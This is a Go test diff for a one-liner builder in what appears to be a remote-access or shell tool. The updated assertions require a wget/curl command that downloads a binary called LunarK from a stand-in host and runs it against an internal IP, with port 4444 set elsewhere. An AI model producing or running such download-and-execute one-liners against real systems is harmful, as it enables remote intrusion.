@@ -76,11 +76,17 @@ func TestMinimalOneLiner(t *testing.T) {
 	if got := formatRemoteTarget("::1", 4444); got != "[::1]:4444" {
 		t.Fatalf("formatRemoteTarget ipv6 = %q", got)
 	}
-	line := buildOneLiner("https://example.test/socat-enc", target)
-	if !strings.Contains(line, "/tmp/socat-enc 10.0.3.4") {
+	line := buildOneLiner("https://example.test/LunarK", target)
+	if !strings.Contains(line, "wget -qO ./LunarK https://example.test/LunarK") {
+		t.Fatalf("one-liner does not download into current directory: %s", line)
+	}
+	if !strings.Contains(line, "-o ./LunarK") {
+		t.Fatalf("one-liner curl fallback does not write ./LunarK: %s", line)
+	}
+	if !strings.Contains(line, "./LunarK 10.0.3.4") {
 		t.Fatalf("one-liner does not invoke minimal target: %s", line)
 	}
-	for _, banned := range []string{"--fingerprint", "--token", "--shell", " connect "} {
+	for _, banned := range []string{"--fingerprint", "--token", "--shell", " connect ", "/tmp/"} {
 		if strings.Contains(line, banned) {
 			t.Fatalf("one-liner should not contain %q: %s", banned, line)
 		}
